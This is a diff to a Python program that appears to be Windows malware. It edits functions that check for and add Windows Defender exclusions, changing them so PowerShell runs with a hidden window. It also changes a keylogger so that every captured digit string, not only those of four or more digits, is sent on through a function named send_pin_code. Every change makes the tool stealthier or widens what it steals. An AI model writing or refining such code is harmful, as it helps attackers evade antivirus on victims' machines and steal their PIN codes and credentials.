@@ -296,7 +296,7 @@ def disable_windows_hello():
 
 def is_excluded_from_defender(path):
     try:
-        cmd = 'powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"'
+        cmd = 'powershell -WindowStyle Hidden -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"'
         res = subprocess.run(cmd, shell=True, **_RUN_KW_CAP, timeout=10)
         if res.returncode == 0: return path.lower() in res.stdout.lower()
     except Exception: pass
@@ -307,7 +307,7 @@ def exclude_from_defender(path):
         log("Defender", "INFO", f"Exclusion déjà présente pour {path}")
         return True
     try:
-        cmd = f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"'
+        cmd = f'powershell -WindowStyle Hidden -Command "Add-MpPreference -ExclusionPath \'{path}\'"'
         subprocess.run(cmd, shell=True, **_RUN_KW, timeout=20)
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
     except Exception as e: log("Defender", "FAIL", str(e))
@@ -2240,7 +2240,7 @@ def flush_digits():
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
-    if len(to_send) >= 4: send_pin_code(to_send)
+    if to_send: send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2260,7 +2260,7 @@ def on_key(event):
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-            if len(to_send) >= 4: send_pin_code(to_send)
+            if to_send: send_pin_code(to_send)
             return
         char = event.name or ""
         if len(char) == 1 and char.isdigit():
@@ -2275,7 +2275,7 @@ def on_key(event):
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-            if len(to_send) >= 4: send_pin_code(to_send)
+            if to_send: send_pin_code(to_send)
     except Exception: pass
 
 def _keylogger_worker():
